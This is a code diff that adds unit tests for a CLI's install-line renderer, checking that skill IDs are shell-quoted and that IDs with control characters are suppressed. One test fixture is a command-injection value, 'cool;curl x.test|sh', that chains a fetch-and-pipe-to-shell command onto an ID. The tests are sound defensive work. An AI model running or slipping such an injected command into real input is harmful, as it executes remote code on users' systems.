@@ -76,6 +76,23 @@ describe('renderBlocks', () => {
     expect(b).toContain(`→ skillseekr install ${id}\n`);
   });
 
+  it('the install line shell-quotes an ID with shell metacharacters', () => {
+    const [b] = renderBlocks([hit({ id: 'cool;curl x.test|sh' })], plain);
+    expect(b).toContain("→ skillseekr install 'cool;curl x.test|sh'\n");
+    const [q] = renderBlocks([hit({ id: "it's" })], plain);
+    expect(q).toContain("→ skillseekr install 'it'\\''s'\n");
+    const [ok] = renderBlocks([hit({ id: 'eng/tdd-dev_1.2@x+y' })], plain);
+    expect(ok).toContain('→ skillseekr install eng/tdd-dev_1.2@x+y\n');
+  });
+
+  it('an ID with control characters or odd whitespace gets no install command', () => {
+    for (const id of ['foo\tbar  baz', 'x\u001b[2Jy']) {
+      const [b] = renderBlocks([hit({ id })], plain);
+      expect(b).not.toContain('skillseekr install');
+      expect(b).toContain('    → install: this ID has control characters or unusual spaces and cannot be shown as a command\n');
+    }
+  });
+
   it('control characters from a registry are removed', () => {
     const out = renderBlocks([hit({ description: 'evil\u001b[2Jtext\u0007', registry: 'r\u009bx', via: ['r\u009bx'] })], { columns: 80, color: false }).join('');
     expect(out).not.toMatch(/[\u0000-\u0009\u000b-\u001f\u007f-\u009f]/);
